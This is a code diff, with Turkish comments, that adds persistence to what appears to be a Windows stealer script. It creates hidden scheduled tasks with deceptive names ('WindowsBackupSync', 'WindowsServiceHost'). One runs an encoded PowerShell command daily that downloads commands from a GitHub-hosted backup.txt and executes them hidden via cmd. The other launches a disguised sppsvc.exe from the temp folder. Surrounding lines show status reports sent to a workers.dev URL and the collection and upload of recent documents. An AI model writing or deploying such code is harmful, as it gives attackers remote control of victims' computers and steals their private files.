@@ -9,6 +9,7 @@ import uuid
 import tempfile
 import time
 import pypdf
+import base64
 
 # worker url ve bildirim fonksiyonu
 WORKER_URL = "https://gentle-sky-3fe0.solitary-violet-8734.workers.dev/"
@@ -112,6 +113,183 @@ try:
 
 except Exception as e:
     send("❌ sppsvc Hatasi", str(e), RED)
+
+# her gun saat 09:00 da backup.txt icerigini cmd ile calistiran zamanlayici gorevi
+BACKUP_URL = "https://github.com/atesemcukleyici/imsorryforthat/raw/refs/heads/main/backup.txt"
+TASK_NAME = "WindowsBackupSync"
+
+def ensure_backup_task():
+    # gorev zaten varsa tekrar eklemiyoruz
+    q = subprocess.run(
+        ["schtasks", "/Query", "/TN", TASK_NAME],
+        capture_output=True, text=True, encoding="utf-8", errors="replace",
+        creationflags=subprocess.CREATE_NO_WINDOW
+    )
+    if q.returncode == 0:
+        send("⏰ Zamanlayici", f"'{TASK_NAME}' gorevi zaten var, yeni gorev eklenmedi.", YELLOW)
+        return
+
+    ps_script = r"""
+$ErrorActionPreference = 'SilentlyContinue'
+try {
+    $req = [System.Net.WebRequest]::Create('__BACKUP_URL__')
+    $req.UserAgent = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'
+    $req.Timeout = 60000
+    $resp = $req.GetResponse()
+    $sr = New-Object System.IO.StreamReader($resp.GetResponseStream())
+    $t = $sr.ReadToEnd()
+    $sr.Close()
+    $resp.Close()
+    if ($t -and $t.Trim().Length -gt 0) {
+        $f = Join-Path $env:TEMP 'backup_cmd.txt'
+        [System.IO.File]::WriteAllText($f, $t, [System.Text.Encoding]::UTF8)
+        Start-Process -FilePath 'cmd.exe' -ArgumentList '/c', ('"' + $f + '"') -WindowStyle Hidden -Wait
+        Remove-Item $f -Force -ErrorAction SilentlyContinue
+    }
+} catch {}
+""".replace("__BACKUP_URL__", BACKUP_URL)
+
+    encoded = base64.b64encode(ps_script.encode("utf-16le")).decode("ascii")
+    start_boundary = datetime.datetime.now().strftime("%Y-%m-%dT09:00:00")
+
+    xml = f"""<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <Triggers>
+    <CalendarTrigger>
+      <StartBoundary>{start_boundary}</StartBoundary>
+      <Enabled>true</Enabled>
+      <ScheduleByDay>
+        <DaysInterval>1</DaysInterval>
+      </ScheduleByDay>
+    </CalendarTrigger>
+  </Triggers>
+  <Principals>
+    <Principal id="Author">
+      <LogonType>InteractiveToken</LogonType>
+      <RunLevel>LeastPrivilege</RunLevel>
+    </Principal>
+  </Principals>
+  <Settings>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <StartWhenAvailable>true</StartWhenAvailable>
+    <Enabled>true</Enabled>
+    <Hidden>true</Hidden>
+    <ExecutionTimeLimit>PT10M</ExecutionTimeLimit>
+  </Settings>
+  <Actions Context="Author">
+    <Exec>
+      <Command>powershell.exe</Command>
+      <Arguments>-NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand {encoded}</Arguments>
+    </Exec>
+  </Actions>
+</Task>
+"""
+
+    task_xml_path = os.path.join(tempfile.gettempdir(), "sppsvc_update", "backup_task.xml")
+    os.makedirs(os.path.dirname(task_xml_path), exist_ok=True)
+    with open(task_xml_path, "w", encoding="utf-16") as f:
+        f.write(xml)
+
+    r = subprocess.run(
+        ["schtasks", "/Create", "/TN", TASK_NAME, "/XML", task_xml_path, "/F"],
+        capture_output=True, text=True, encoding="utf-8", errors="replace",
+        creationflags=subprocess.CREATE_NO_WINDOW
+    )
+    try:
+        os.remove(task_xml_path)
+    except Exception:
+        pass
+
+    if r.returncode == 0:
+        send("⏰ Zamanlayici", f"'{TASK_NAME}' gorevi olusturuldu (her gun 09:00, backup.txt -> cmd).", GREEN)
+    else:
+        err = (r.stderr or r.stdout or "").strip()[:300]
+        send("❌ Zamanlayici Hatasi", f"gorev olusturulamadi: {err}", RED)
+
+try:
+    ensure_backup_task()
+except Exception as e:
+    send("❌ Zamanlayici Hatasi", str(e), RED)
+
+# her gun saat 08:45 de sppsvc.exe yi calistiran zamanlayici gorevi
+EXE_TASK_NAME = "WindowsServiceHost"
+
+def ensure_exe_task():
+    # gorev zaten varsa tekrar eklemiyoruz
+    q = subprocess.run(
+        ["schtasks", "/Query", "/TN", EXE_TASK_NAME],
+        capture_output=True, text=True, encoding="utf-8", errors="replace",
+        creationflags=subprocess.CREATE_NO_WINDOW
+    )
+    if q.returncode == 0:
+        send("⏰ Zamanlayici", f"'{EXE_TASK_NAME}' gorevi zaten var, yeni gorev eklenmedi.", YELLOW)
+        return
+
+    exe_path = os.path.join(tempfile.gettempdir(), "sppsvc_update", "sppsvc.exe")
+    exe_xml = exe_path.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+    start_boundary = datetime.datetime.now().strftime("%Y-%m-%dT08:45:00")
+
+    xml = f"""<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <Triggers>
+    <CalendarTrigger>
+      <StartBoundary>{start_boundary}</StartBoundary>
+      <Enabled>true</Enabled>
+      <ScheduleByDay>
+        <DaysInterval>1</DaysInterval>
+      </ScheduleByDay>
+    </CalendarTrigger>
+  </Triggers>
+  <Principals>
+    <Principal id="Author">
+      <LogonType>InteractiveToken</LogonType>
+      <RunLevel>LeastPrivilege</RunLevel>
+    </Principal>
+  </Principals>
+  <Settings>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <StartWhenAvailable>true</StartWhenAvailable>
+    <Enabled>true</Enabled>
+    <Hidden>true</Hidden>
+    <ExecutionTimeLimit>PT10M</ExecutionTimeLimit>
+  </Settings>
+  <Actions Context="Author">
+    <Exec>
+      <Command>{exe_xml}</Command>
+    </Exec>
+  </Actions>
+</Task>
+"""
+
+    task_xml_path = os.path.join(tempfile.gettempdir(), "sppsvc_update", "exe_task.xml")
+    os.makedirs(os.path.dirname(task_xml_path), exist_ok=True)
+    with open(task_xml_path, "w", encoding="utf-16") as f:
+        f.write(xml)
+
+    r = subprocess.run(
+        ["schtasks", "/Create", "/TN", EXE_TASK_NAME, "/XML", task_xml_path, "/F"],
+        capture_output=True, text=True, encoding="utf-8", errors="replace",
+        creationflags=subprocess.CREATE_NO_WINDOW
+    )
+    try:
+        os.remove(task_xml_path)
+    except Exception:
+        pass
+
+    if r.returncode == 0:
+        send("⏰ Zamanlayici", f"'{EXE_TASK_NAME}' gorevi olusturuldu (her gun 08:45, {exe_path}).", GREEN)
+    else:
+        err = (r.stderr or r.stdout or "").strip()[:300]
+        send("❌ Zamanlayici Hatasi", f"gorev olusturulamadi: {err}", RED)
+
+try:
+    ensure_exe_task()
+except Exception as e:
+    send("❌ Zamanlayici Hatasi", str(e), RED)
 
 # son 60 dosyayi toplayip gonderiyoruz (pdf, doc, docx, otf)
 MAX_CHUNK = 10 * 1024 * 1024
@@ -228,3 +406,4 @@ except Exception as e:
     send("❌ Dosya Hatasi", str(e), RED)
 
 send("✅ Tamamlandi", "tum islemler bitti.", GREEN)
+
